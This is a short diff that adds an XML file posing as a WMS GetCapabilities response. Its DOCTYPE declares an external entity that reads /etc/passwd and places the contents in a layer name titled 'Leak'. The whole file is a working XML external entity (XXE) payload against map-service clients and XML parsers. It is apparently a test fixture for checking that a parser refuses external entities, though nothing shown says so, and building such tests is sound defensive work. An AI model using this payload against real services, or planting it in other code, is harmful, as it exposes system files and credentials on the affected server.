@@ -1,0 +1,9 @@
+<?xml version="1.0"?>
+<!DOCTYPE WMS_Capabilities [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<WMS_Capabilities version="1.3.0">
+  <Capability>
+    <Layer><Name>&xxe;</Name><Title>Leak</Title><CRS>EPSG:3857</CRS></Layer>
+  </Capability>
+</WMS_Capabilities>
